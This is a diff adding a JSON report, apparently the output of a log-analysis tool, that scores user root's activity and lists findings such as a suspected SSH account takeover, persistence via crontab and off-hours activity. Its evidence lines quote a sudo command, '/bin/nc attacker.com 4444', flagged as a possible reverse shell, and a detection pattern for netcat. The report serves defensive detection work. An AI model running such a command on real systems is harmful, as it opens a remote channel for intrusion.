@@ -1,0 +1,60 @@
+{
+  "generated_at": "2025-12-01T11:03:41.471234",
+  "users": [
+    {
+      "user": "root",
+      "total_events": 6,
+      "risk_score": 100,
+      "ips": [
+        "10.0.0.5"
+      ],
+      "findings": [
+        {
+          "ts": "2025-01-10T02:05:19",
+          "category": "CREDENTIAL_ABUSE",
+          "severity": "CRITICAL",
+          "title": "Possible account takeover",
+          "details": "Authentication succeeded for user 'root' from 10.0.0.5 after 3 failures in same context.",
+          "src_ip": "10.0.0.5",
+          "evidence": "Jan 10 02:05:19 server sshd[1234]: Accepted password for root from 10.0.0.5 port 5555 ssh2"
+        },
+        {
+          "ts": "2025-01-10T02:05:21",
+          "category": "ADMIN_MISUSE",
+          "severity": "CRITICAL",
+          "title": "Suspicious privileged command",
+          "details": "Potential reverse shell or tunneling via sudo. Command: /bin/nc attacker.com 4444",
+          "src_ip": null,
+          "evidence": "Jan 10 02:05:21 server sudo: root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/bin/nc attacker.com 4444"
+        },
+        {
+          "ts": "2025-01-10T03:10:00",
+          "category": "ADMIN_MISUSE",
+          "severity": "HIGH",
+          "title": "Suspicious privileged command",
+          "details": "Persistence-related privileged change (cron/systemd). Command: crontab -e",
+          "src_ip": null,
+          "evidence": "Jan 10 03:10:00 server sudo: root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=crontab -e"
+        },
+        {
+          "ts": "2025-01-10T02:05:21",
+          "category": "MALICIOUS_PATTERN",
+          "severity": "CRITICAL",
+          "title": "Malicious command pattern detected",
+          "details": "Patterns matched: nc ",
+          "src_ip": null,
+          "evidence": "Jan 10 02:05:21 server sudo: root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=/bin/nc attacker.com 4444"
+        },
+        {
+          "ts": "2025-01-10T03:10:00",
+          "category": "TIME_ANOMALY",
+          "severity": "MEDIUM",
+          "title": "Multiple activities at unusual hours",
+          "details": "User 'root' has 6 events between 00:00–06:00.",
+          "src_ip": null,
+          "evidence": "Jan 10 03:10:00 server sudo: root : TTY=pts/0 ; PWD=/root ; USER=root ; COMMAND=crontab -e"
+        }
+      ]
+    }
+  ]
+}
